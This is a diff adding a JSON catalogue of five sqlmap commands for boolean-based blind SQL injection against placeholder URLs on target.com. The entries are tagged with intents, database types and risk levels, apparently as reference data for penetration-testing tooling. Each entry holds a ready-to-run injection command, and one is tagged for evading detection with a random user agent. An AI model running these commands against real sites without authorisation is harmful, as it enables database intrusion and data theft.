@@ -1,0 +1,75 @@
+[
+  {
+    "tool": "sqlmap",
+    "category": "boolean_based",
+    "description": "Perform boolean-based blind SQL injection testing",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=B",
+    "intent": [
+      "boolean blind sqli",
+      "infer database responses",
+      "blind injection testing"
+    ],
+    "technique": "boolean-based",
+    "dbms": [
+      "MySQL",
+      "PostgreSQL",
+      "MSSQL"
+    ],
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "boolean_based",
+    "description": "Boolean-based testing using cookies",
+    "command": "sqlmap -u \"http://target.com/profile.php?id=1\" --cookie=\"PHPSESSID=test\" --technique=B",
+    "intent": [
+      "cookie injection",
+      "authenticated testing",
+      "session based injection"
+    ],
+    "technique": "boolean-based",
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "boolean_based",
+    "description": "Boolean blind testing with forced DBMS",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --dbms=mysql --technique=B",
+    "intent": [
+      "mysql blind testing",
+      "forced dbms testing",
+      "targeted boolean injection"
+    ],
+    "technique": "boolean-based",
+    "dbms": [
+      "MySQL"
+    ],
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "boolean_based",
+    "description": "Boolean blind testing with random user agent",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --random-agent --technique=B",
+    "intent": [
+      "evade detection",
+      "rotate user agent",
+      "stealth blind injection"
+    ],
+    "technique": "boolean-based",
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "boolean_based",
+    "description": "Boolean blind testing through proxy",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --proxy=\"http://127.0.0.1:8080\" --technique=B",
+    "intent": [
+      "burp proxy testing",
+      "traffic inspection",
+      "proxy injection testing"
+    ],
+    "technique": "boolean-based",
+    "risk_level": "medium"
+  }
+]
